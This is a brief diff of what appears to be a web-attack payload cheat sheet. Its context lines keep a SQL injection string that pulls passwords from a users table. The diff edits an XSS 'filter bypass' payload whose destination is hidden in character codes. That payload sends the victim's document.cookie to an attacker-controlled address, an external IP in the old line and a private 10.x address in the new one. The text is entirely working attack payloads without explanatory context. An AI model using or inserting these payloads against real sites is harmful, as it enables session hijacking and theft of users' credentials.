@@ -18,4 +18,4 @@ after hex-decode
 `' union select 1,password from users limit 0,1#`
 
 # xss filter bypass
-<button autofocus onfocus=window.location=String.fromCharCode(104,116,116,112,58,47,47,49,56,56,46,49,50,48,46,50,50,53,46,49,53,49,47,49,46,112,104,112)+document+String.fromCharCode(46)+cookie>Base64</button>
+<button autofocus onfocus=window.location=String.fromCharCode(104,116,116,112,58,47,47,49,48,46,49,48,46,49,48,46,49,47,49,46,112,104,112)+document+String.fromCharCode(46)+cookie>Base64</button>
